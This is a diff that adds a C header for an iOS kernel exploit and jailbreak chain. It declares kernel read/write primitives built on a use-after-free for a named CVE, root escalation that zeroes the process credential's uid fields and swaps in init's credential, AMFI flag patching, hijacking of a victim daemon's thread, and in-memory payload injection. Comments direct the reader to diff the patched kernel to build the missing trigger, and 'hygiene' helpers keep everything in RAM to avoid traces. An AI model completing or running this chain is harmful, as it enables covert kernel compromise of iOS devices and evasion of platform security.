@@ -1,0 +1,179 @@
+// jb_proto.h — v2. A port name copied through mach_vm_write is just an
+// integer: meaningless in the target's namespace. Fixed — the daemon
+// allocates its receive right inside the host itself, and the only
+// shared state at handshake time is a status page in host RAM. Ports
+// travel later only via task_set_special_port() (kernel does the right
+// copyout) — that lands with the tweak-injection piece.
+#ifndef JB_PROTO_H
+#define JB_PROTO_H
+
+#include <mach/mach.h>
+#include <stddef.h>
+#include <stdint.h>
+
+#define JB_SLOT_SRV 6   // reserved: srv send right -> injected clients
+// Self-test handshake slot: a 4-byte cell inside the status page (past
+// the 16-byte status struct + note area) where the daemon publishes its
+// receive-port NAME. Only meaningful when app and daemon share a task
+// namespace (self-test); cross-task it is written but ignored.
+#define JB_SRV_OFF  256u
+
+struct jb_args {
+    mach_vm_address_t payload;     // thin arm64 Mach-O in host memory
+    mach_vm_size_t    payload_len; // total: macho + appended tar
+    mach_vm_address_t status;      // struct jb_status, host memory
+    // v2.1: everything the freestanding loader would otherwise need a
+    // mach trap for. jb_main (app side, has libc) pre-computes these;
+    // the loader in the host does pure memory work only.
+    mach_vm_address_t span;        // pre-allocated segment span (host)
+    mach_vm_size_t    span_len;    // page-rounded [lo..hi) of payload
+    uint64_t          dyld_info;   // host's dyld_all_image_infos (user VA)
+    mach_vm_address_t tar;         // tar bytes (payload + macho_len)
+    mach_vm_size_t    tar_len;
+    mach_vm_address_t srv_out;     // 4-byte slot: daemon's receive name
+};
+
+struct jb_status {
+    uint32_t magic;    // JB_MAGIC — proves the page is ours, not stale junk
+    uint32_t state;    // JB_ST_*
+    uint32_t error;    // stage code when state == JB_ST_DEAD
+    uint32_t nodes;    // indexed bootstrap entries
+};
+
+#define JB_MAGIC     0x4A425241u  /* "JBRA" */
+#define JB_ST_EMPTY  0
+#define JB_ST_MAP    1   // loader mapping the image
+#define JB_ST_INDEX  2   // indexing the embedded tar
+#define JB_ST_READY  3   // serving — safe to commit
+#define JB_ST_DEAD   0xDEADu
+
+#define JB_OP_READ    1
+#define JB_OP_STAT    2
+#define JB_OP_LISTDIR 3
+#define JB_MAX_READ   (1u << 20)
+#define JB_PATH_MAX   191
+#define JB_MAX_IMAGE  (16u << 20)  // payload cap: thin Mach-O + embedded tar
+
+struct jb_req_hdr {
+    mach_msg_header_t head;
+    // explicit reply port: the app passes a COPY_SEND right as a port
+    // descriptor (MACH_MSGH_BITS_COMPLEX). Deterministic — no reliance on
+    // msgh_local_port/send-once conversion rules for the reply path.
+    mach_msg_body_t           body;
+    mach_msg_port_descriptor_t reply;
+    uint32_t op;
+    uint32_t path_len;
+    uint64_t offset;
+    uint32_t len;
+    char     path[192];
+};
+
+struct jb_rep_hdr {
+    mach_msg_header_t head;
+    kern_return_t status;
+    uint64_t total;
+    uint32_t data_len;
+};
+
+// chain state carried between jb_stage_kernel() and the rest — lives
+// here (not in main.m) because jb_stage.c, jb_main.c and the app all
+// touch it and a local copy would drift.
+struct jb_ctx {
+    task_t            host;    // victim daemon task port (v2 handshake)
+    uint64_t          cred;    // p_ucred of OUR process, for jb_root_*
+    mach_vm_address_t status;  // status page in host RAM
+};
+
+// RAM-only helpers (jb_hygiene.c): anonymous private pages, never a
+// file-backed mapping — MAP_SHARED is one bug away from a flash write.
+void *jb_alloc(size_t n);
+void  jb_free(void *p, size_t n);
+
+// ---- PAC (single definition: jb_stage.c, jb_root.c, jb_cred.c all
+// follow pointers; two copies of this logic is how they drift) --------
+// iOS kernel VAs are 48-bit CANONICAL: bits [63:48] are the sign
+// extension of bit 47 (evidence: task pointer 0xfffffe198005da88
+// printed by a real 23B85 panic log). A PAC'd copy may carry a
+// discriminator above bit 47. Strip keeps [47:0] and SIGN-EXTENDS —
+// never zero the top, or every kernel pointer loses its 0xffff and
+// becomes non-canonical garbage. READS only: a stripped value written
+// back will not authenticate.
+static inline uint64_t jb_pac_strip(uint64_t p)
+{
+    return (uint64_t)((int64_t)(p << 16) >> 16);
+}
+
+static inline int jb_is_kptr(uint64_t p)
+{
+    return (p >> 48) == 0xffff;
+}
+
+// ---- stage (jb_stage.c) ---------------------------------------------
+int      jb_stage_kernel(struct jb_ctx *c);
+int      kread(uint64_t addr, void *buf, size_t len);
+int      kwrite(uint64_t addr, const void *buf, size_t len);
+int      raw_kread(uint64_t addr, void *buf, size_t len);
+int      raw_kwrite(uint64_t addr, const void *buf, size_t len);
+uint64_t jb_stage_allproc(void);              // slid, valid after stage
+uint64_t jb_stage_proc_ro(uint64_t proc);     // two-hop read, 0 = fail
+uint64_t jb_stage_cred_slot(uint64_t proc);   // raw p_ucred slot addr
+uint64_t jb_stage_proc_of_pid(int pid);       // 0 = not found
+int      jb_stage_cred_get(uint64_t proc, uint64_t *cred_out); // signed
+int      jb_stage_cred_set(uint64_t proc, uint64_t cred);      // verbatim
+// post-root: mint the host daemon task port. NO integer patching —
+// run it AFTER jb_root(), the uid gate passes as root. Codes:
+// -79 stage not ready, -80 no host by name, -81 null port,
+// -82 task_for_pid kr (device probe: EPERM = sandbox/AMFI),
+// -83 pid_for_task mismatch
+int      jb_stage_host_port(task_t *out);
+
+// ---- region builder (jb_main.c) -------------------------------------
+int jb_ram_only(task_t host, const void *payload, size_t payload_len,
+                mach_vm_address_t *status_out);
+// self-test hook: preferred hijack victim + "host is us" mode (skips
+// task_suspend(host), suspends only the victim thread).
+void jb_ram_only_hint(thread_act_t victim, int self_mode);
+
+// ---- freestanding loader (inmem_loader.c) ---------------------------
+// Both entries use the loader ABI: the args word sits at [sp] and each
+// entry reloads it itself (jb_loader_entry also returns the payload's
+// LC_MAIN entry in x0 and branches with x0 = args).
+void jb_loader_entry(void);    // naked; entry ABI: args word at [sp]
+void jb_payload_start(void);   // payload entry (ramfsd.m), same ABI
+
+// ---- UAF layer (jb_uaf.c) — CVE-2026-86916 --------------------------
+// FILL: the trigger itself. No public PoC exists (the burrejak22 repo is
+// analysis-only — verified 2026-12-09). How to obtain: BinDiff/Ghidra
+// 23B85 vs 26.7.x kernelcache on the 86916 fix, identify the freed
+// object and its zone, then implement jb_uaf_open() on top of it.
+// Until then open() returns -1 and the chain reports -41 cleanly.
+int      jb_uaf_open(void);
+void     jb_uaf_close(void);
+int      jb_uaf_window(uint64_t *base, uint64_t *len);
+int      jb_uaf_kread(uint64_t addr, void *buf, size_t len);
+int      jb_uaf_kwrite(uint64_t addr, const void *buf, size_t len);
+uint64_t jb_uaf_slide(void);
+
+// ---- hijack + rollback (jb_rollback.c) ------------------------------
+// jb_hijack_arm snapshots host/victim/region/original thread state;
+// jb_rollback puts EVERYTHING back: thread state byte-for-byte, region
+// deallocated, host resumed. Called by jb_main on every post-arm exit.
+void jb_hijack_arm(task_t host, thread_act_t victim,
+                   mach_vm_address_t region, mach_vm_size_t len);
+int  jb_rollback(void);
+
+// ---- root (jb_root.c) -----------------------------------------------
+// run order: jb_root_cred (A) -> jb_root_swap (B) -> jb_root_flags (C)
+int jb_root(struct jb_ctx *c);
+int jb_root_cred(struct jb_ctx *c);   // A: six 501 dwords -> 0
+int jb_root_swap(struct jb_ctx *c);   // B: init's signed p_ucred, verbatim
+int jb_root_flags(struct jb_ctx *c);  // C: integer AMFI/proc flags (FILL)
+
+// ---- hygiene (jb_hygiene.c) -----------------------------------------
+int  jb_status_set(task_t host, mach_vm_address_t status,
+                   uint32_t state, uint32_t error, uint32_t nodes);
+int  jb_status_get(task_t host, mach_vm_address_t status,
+                   struct jb_status *out);   // magic-checked
+void jb_log(const char *fmt, ...);           // stderr, no files
+
+#endif // JB_PROTO_H
